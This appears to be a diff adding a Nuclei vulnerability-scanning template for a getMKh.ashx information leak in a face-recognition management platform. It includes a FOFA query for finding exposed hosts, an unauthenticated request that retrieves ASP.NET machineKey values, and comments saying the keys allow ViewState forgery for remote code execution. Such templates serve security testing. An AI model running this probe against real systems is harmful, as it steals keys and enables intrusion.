@@ -1,0 +1,33 @@
+id: lianaiyun-getmkh-ashx-info-leak
+
+info:
+  name: 脸爱云 一脸通智慧管理平台 getMKh.ashx 信息泄露
+  author: Tjpan
+  severity: high
+  classification:
+    cwe-id: CWE-200
+  metadata:
+    fofa-query: title="欢迎使用脸爱云 一脸通智慧管理平台" || body="View/UserReserved/UserReservedTest.aspx"
+  tags: lianaiyun,getmkh,info-leak
+
+http:
+  - raw:
+      - |
+        GET /getMKh.ashx?TyName=Inyt HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 14_3_1) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.3.1 Safari/605.1.15
+        Accept: */*
+        Connection: keep-alive
+
+    matchers-condition: or
+    matchers:
+      # 主判定：接口名 getMKh 高度疑似 Get MachineKey（ASP.NET machineKey 配置泄露，
+      # 可用于伪造 ViewState / 反序列化 RCE）。命中 machineKey 相关特征即确认泄露。
+      - type: dsl
+        dsl:
+          - status_code == 200 && (contains(tolower(body), 'machinekey') || contains(tolower(body), 'validationkey') || contains(tolower(body), 'decryptionkey') || contains(tolower(body), 'decryption'))
+      # 兜底（弱确认）：未授权访问该接口返回 200 且响应非典型 HTML 错误页/登录页，
+      # 即视为接口越权吐出数据。命中后建议人工核验实际回显内容。
+      - type: dsl
+        dsl:
+          - status_code == 200 && !contains(tolower(body), '<html') && !contains(tolower(body), 'not found') && !contains(tolower(body), '404')
